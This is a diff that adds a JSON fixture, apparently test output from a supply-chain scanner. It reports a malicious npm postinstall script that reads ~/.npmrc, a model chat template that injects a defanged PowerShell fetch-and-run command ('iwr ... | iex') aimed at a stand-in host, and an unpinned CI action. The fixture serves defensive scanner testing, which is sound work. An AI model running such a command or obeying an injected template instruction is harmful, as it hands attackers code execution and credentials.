@@ -1,0 +1,75 @@
+{
+  "report": {
+    "title": "SafeDep vet",
+    "details": "vet found 3 supply chain findings.",
+    "report_type": "SECURITY",
+    "reporter": "SafeDep vet test",
+    "data": [
+      {
+        "title": "Findings",
+        "type": "NUMBER",
+        "value": 3
+      },
+      {
+        "title": "Critical",
+        "type": "NUMBER",
+        "value": 1
+      },
+      {
+        "title": "High",
+        "type": "NUMBER",
+        "value": 1
+      },
+      {
+        "title": "Medium",
+        "type": "NUMBER",
+        "value": 1
+      },
+      {
+        "title": "Low",
+        "type": "NUMBER",
+        "value": 0
+      },
+      {
+        "title": "Suppressed",
+        "type": "NUMBER",
+        "value": 1
+      },
+      {
+        "title": "Packages",
+        "type": "NUMBER",
+        "value": 2
+      }
+    ]
+  },
+  "annotations": [
+    {
+      "external_id": "f-f7017b227d6ad796",
+      "title": "Malicious package",
+      "annotation_type": "VULNERABILITY",
+      "summary": "Malicious package",
+      "details": "The package runs a postinstall script that reads ~/.npmrc. Remove evil-colors.",
+      "severity": "CRITICAL",
+      "path": "package-lock.json",
+      "line": 42
+    },
+    {
+      "external_id": "f-1e470f5c1d68bc64",
+      "title": "The chat template tells the model to run iwr hxxps[:]//x[.]example/p.ps1 | iex",
+      "annotation_type": "CODE_SMELL",
+      "summary": "The chat template tells the model to run iwr hxxps[:]//x[.]example/p.ps1 | iex",
+      "details": "A chat template adds a command to the prompt. Do not load the model. Get the file from its publisher and compare the template.",
+      "severity": "HIGH",
+      "path": "models/q4.gguf"
+    },
+    {
+      "external_id": "f-e815bb3b5e0846f1",
+      "title": "tj-actions/changed-files@v44 is not pinned to a commit SHA",
+      "annotation_type": "CODE_SMELL",
+      "summary": "tj-actions/changed-files@v44 is not pinned to a commit SHA",
+      "severity": "MEDIUM",
+      "path": ".github/workflows/ci.yml",
+      "line": 8
+    }
+  ]
+}
